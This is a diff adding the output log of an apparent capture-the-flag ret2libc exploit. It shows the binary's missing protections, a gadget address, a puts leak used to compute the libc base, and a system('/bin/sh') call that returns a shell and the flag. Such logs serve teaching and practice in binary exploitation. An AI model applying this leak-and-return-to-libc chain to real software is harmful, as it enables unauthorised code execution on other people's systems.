@@ -1,0 +1,10 @@
+    protections: arch=amd64 RELRO=Partial canary=False NX=True PIE=False
+    disassembly: 4011e5:	lea    rax,[rbp-0x20]  ->  buffer at rbp-0x20
+    libc: /usr/lib/x86_64-linux-gnu/libc.so.6
+    pop rdi; ret: 0x4011c5
+[*] Stage 1: puts(puts@GOT) then return to main
+    leaked puts address: 0x7fe4d2087cc0
+    libc base: 0x7fe4d2000000
+[*] Stage 2: system('/bin/sh') with gadgets from libc
+    shell output: b'FLAG{leak_then_return_to_libc}\n'
+[+] FLAG: FLAG{leak_then_return_to_libc}
